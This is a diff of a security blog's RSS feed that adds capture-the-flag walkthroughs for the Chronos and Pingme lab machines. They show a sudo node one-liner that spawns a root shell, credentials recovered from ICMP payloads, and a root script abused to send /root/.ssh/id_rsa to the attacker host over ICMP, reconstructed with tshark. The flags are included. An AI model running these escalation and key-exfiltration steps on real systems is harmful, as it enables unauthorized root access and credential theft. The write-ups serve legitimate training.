+<p>A root shell can be spawned directly using Node&rsquo;s <code>child_process</code> module:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo /usr/local/bin/node -e <span style="color:#e6db74">&#39;require(&#34;child_process&#34;).spawn(&#34;/bin/sh&#34;,{stdio:[0,1,2]})&#39;</span>
+</span></span></code></pre></div><p><img alt="Sudo Permissions" loading="lazy" src="/images/vulnhub/chronos/sudo_perm_imera.png"></p>
+<p>Executing the command immediately spawned a root shell, completing the privilege escalation.</p>
+<hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user.txt
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>byBjaHJvbm9zIHBlcm5hZWkgZmlsZSBtb3UK
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Decoded:
+</span></span><span style="display:flex;"><span>o chronos pernaei file mou
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>root.txt
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>YXBvcHNlIHNpb3BpIG1hemV1b3VtZSBvbmVpcmEK
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Decoded:
+</span></span><span style="display:flex;"><span>apopse siopi mazeuoume oneira
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Pingme - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/pingme/</link>
       <pubDate>Sat, 11 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/pingme/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.21&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access by recovering credentials leaked through ICMP packets, and escalate privileges by abusing a root-owned script that allowed arbitrary file transmission over ICMP.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/pingme/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.21 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.4p1 Debian 5 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    nginx 1.18.0
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info: OS: Linux
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only SSH and HTTP were exposed. Since SSH did not provide an entry point yet, I started with web enumeration.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Pingme machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.21</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access by recovering credentials leaked through ICMP packets, and escalate privileges by abusing a root-owned script that allowed arbitrary file transmission over ICMP.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/pingme/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.21 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.4p1 Debian 5 (protocol 2.0)
+</span></span><span style="display:flex;"><span>80/tcp open  http    nginx 1.18.0
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux
+</span></span></code></pre></div><p>Only SSH and HTTP were exposed. Since SSH did not provide an entry point yet, I started with web enumeration.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="web-enumeration">Web Enumeration</h3>
+<p>Browsing to port <strong>80</strong> revealed a very simple web page that immediately pinged my machine. There was no input field or any functionality to interact with; it simply displayed the ping output.</p>
+<p><img alt="Ping page" loading="lazy" src="/images/hmv/pingme/http.png"></p>
+<p>The page source also didn&rsquo;t reveal anything useful, so I moved on to inspecting the network traffic.</p>
+<p>To verify what was happening, I captured the ICMP traffic on my machine using:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>tcpdump -ni any <span style="color:#e6db74">&#34;icmp[0] == 8&#34;</span>
+</span></span></code></pre></div><p>The web application was indeed sending ICMP Echo Requests to my machine.</p>
+<p>Since the application communicated through ICMP, I focused on inspecting the packet payload rather than the HTTP response.</p>
+<hr>
+<h3 id="capturing-icmp-packets">Capturing ICMP Packets</h3>
+<p>While inspecting the captured packets, I noticed that the ICMP payload contained more than just the standard ping data. The application was leaking information inside the packet payload.</p>
+<p>The first packets revealed the username:</p>
+<p><img alt="ICMP username" loading="lazy" src="/images/hmv/pingme/user_icmp.png"></p>
+<p>Subsequent packets revealed the password:</p>
+<p><img alt="ICMP password" loading="lazy" src="/images/hmv/pingme/passwd_icmp.png"></p>
+<p>Recovered credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: pinger
+</span></span><span style="display:flex;"><span>Password: P!ngM3
+</span></span></code></pre></div><p>Since SSH was the only other exposed service, I used the recovered credentials to authenticate successfully.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="pinger--root">pinger → root</h3>
+<p>After logging in, I checked the home directory. Besides the user flag, nothing particularly interesting was present.</p>
+<p>The next step was checking sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="sudo permissions" loading="lazy" src="/images/hmv/pingme/sudo_perm.png"></p>
+<p>The <code>pinger</code> user could execute:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/local/sbin/sendfileping
+</span></span></code></pre></div><p>as <strong>root</strong> without supplying a password.</p>
+<p>I first checked whether the script itself was writable, but it wasn&rsquo;t.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ls -l /usr/local/sbin/sendfileping
+</span></span></code></pre></div><p><img alt="Script permissions" loading="lazy" src="/images/hmv/pingme/src_perm.png"></p>
+<p>Inspecting the file showed that it was a Bash script accepting two arguments:</p>
+<ul>
+<li>Destination IP</li>
+<li>File to transmit</li>
+</ul>
+<p><img alt="Script Code" loading="lazy" src="/images/hmv/pingme/src_send.png"></p>
+<p>Since the script could read arbitrary files as root, I used it to send <code>/root/.ssh/id_rsa</code> to my machine. The file was transmitted through ICMP packets, which I captured and reconstructed.</p>
+<p>On my machine, I captured and reconstructed the transmitted packets using:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>tshark -i vboxnet0 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-f <span style="color:#e6db74">&#34;src 10.10.10.21 and icmp&#34;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-c <span style="color:#ae81ff">2602</span> -x |
+</span></span><span style="display:flex;"><span>grep <span style="color:#e6db74">&#34;^0060&#34;</span> |
+</span></span><span style="display:flex;"><span>awk <span style="color:#e6db74">&#39;{print $NF}&#39;</span> |
+</span></span><span style="display:flex;"><span>cut -c2 |
+</span></span><span style="display:flex;"><span>xargs |
+</span></span><span style="display:flex;"><span>sed <span style="color:#e6db74">&#34;s/ //g&#34;</span> |
+</span></span><span style="display:flex;"><span>sed <span style="color:#e6db74">&#34;s/\./\n/g&#34;</span> |
+</span></span><span style="display:flex;"><span>tee root_rsa
+</span></span></code></pre></div><p>Command breakdown:</p>
+<ul>
+<li><code>-i vboxnet0</code> captures traffic on the VirtualBox Host-Only interface.</li>
+<li><code>-f</code> limits the capture to ICMP packets from the target.</li>
+<li><code>-c 2602</code> captures enough packets to reconstruct the transmitted file.</li>
+<li><code>-x</code> prints packet contents in hexadecimal and ASCII format.</li>
+<li><code>grep</code> and <code>awk</code> extract the relevant ASCII data from each packet.</li>
+<li><code>xargs</code> joins everything into one line.</li>
+<li>The first <code>sed</code> removes spaces.</li>
+<li>The second <code>sed</code> restores the original line structure by replacing <code>.</code> characters with newlines.</li>
+<li><code>tee</code> saves the recovered key.</li>
+</ul>
+<p>The reconstructed key looked like:</p>
+<p><img alt="Recovered root key" loading="lazy" src="/images/hmv/pingme/root_rsa.png"></p>
+<p>The reconstructed key required one final manual adjustment. The header and footer appeared as:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>-----BEGIN0OPENSSH0PRIVATE0KEY-----
+</span></span><span style="display:flex;"><span>...
+</span></span><span style="display:flex;"><span>-----END0OPENSSH0PRIVATE0KEY-----
+</span></span></code></pre></div><p>Replace the <code>0</code> characters with spaces:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>-----BEGIN OPENSSH PRIVATE KEY-----
+</span></span><span style="display:flex;"><span>...
+</span></span><span style="display:flex;"><span>-----END OPENSSH PRIVATE KEY-----
+</span></span></code></pre></div><p>After fixing the key, I changed its permissions and authenticated as root:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod <span style="color:#ae81ff">600</span> root_rsa
+</span></span><span style="display:flex;"><span>ssh -i root_rsa root@10.10.10.21
+</span></span></code></pre></div><p><img alt="Root shell" loading="lazy" src="/images/hmv/pingme/ssh_root.png"></p>
+<p>The same technique can also be used to retrieve the root flag directly. Instead of supplying <code>/root/.ssh/id_rsa</code>, <code>/root/root.txt</code> can be provided as the file argument and reconstructed from the captured ICMP traffic.</p>
+<p><img alt="Root flag extraction" loading="lazy" src="/images/hmv/pingme/root_flag.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>pinger:P!ngM3
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:HMV{ICMPisSafe}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:HMV{ICMPcanBeAbused}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
